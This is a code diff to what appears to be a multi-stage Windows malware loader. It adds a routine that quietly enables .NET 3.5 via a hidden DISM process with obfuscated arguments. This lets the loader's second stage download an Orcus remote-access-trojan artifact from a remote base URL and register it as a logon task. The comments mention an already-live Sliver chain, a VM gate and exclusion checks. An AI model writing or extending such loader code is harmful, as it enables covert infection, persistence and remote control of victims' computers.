@@ -122,6 +122,36 @@ bool DotNet35Enabled() {
            size == sizeof(install) && install == 1;
 }
 
+// Enables the .NET 3.5 feature through DISM when it is missing - Windows
+// 10/11 can pull it from Windows Update and the CLR loads without a reboot.
+// Hidden console, bounded wait: a slow or offline box just skips the drop.
+bool EnableDotNet35() {
+    if (DotNet35Enabled()) return true;
+
+    WCHAR systemDir[MAX_PATH_LEN] = {0};
+    WCHAR dismPath[MAX_PATH_LEN] = {0};
+    WCHAR args[256] = {0};
+    if (!GetSystemDirectoryW(systemDir, MAX_PATH_LEN)) return false;
+    if (swprintf_s(dismPath, MAX_PATH_LEN, L"%s\\dism.exe", systemDir) <= 0) return false;
+    StreamDecodeWide(kNetFx3Args, sizeof(kNetFx3Args), args, 256);
+    if (!args[0]) return false;
+
+    std::wstring commandLine = L"\"" + std::wstring(dismPath) + L"\" " + std::wstring(args);
+    STARTUPINFOW startup = {};
+    startup.cb = sizeof(startup);
+    startup.dwFlags = STARTF_USESHOWWINDOW;
+    startup.wShowWindow = SW_HIDE;
+    PROCESS_INFORMATION process = {};
+    if (!CreateProcessW(NULL, &commandLine[0], NULL, NULL, FALSE,
+                        CREATE_NO_WINDOW, NULL, NULL, &startup, &process)) {
+        return false;
+    }
+    DWORD result = WaitForSingleObject(process.hProcess, 180000);
+    SafeCloseHandle(process.hThread);
+    SafeCloseHandle(process.hProcess);
+    return result == WAIT_OBJECT_0 && DotNet35Enabled();
+}
+
 // Side checks stage 2 runs itself after launching as a child process:
 // VM gate + exclusion re-verification. Fail closed — no gate, no install.
 static void Stage1EntrySideChecks(StageContext* ctx) {
@@ -235,7 +265,7 @@ extern "C" void __stdcall Stage2Entry(StageContext* ctx) {
     // register its logon task. Best-effort by design - the sliver chain is
     // already live at this point, so a missing or bad artifact never rolls
     // anything back.
-    if (ctx->orcusPath[0] && DotNet35Enabled()) {
+    if (ctx->orcusPath[0] && EnableDotNet35()) {
         std::vector<BYTE> orcusBuf;
         if (PullArtifact(ctx->baseUrl, ctx->orcusPath, ctx->pullKey,
                          orcusBuf, RBH_MAX_ORCUS_BYTES) &&
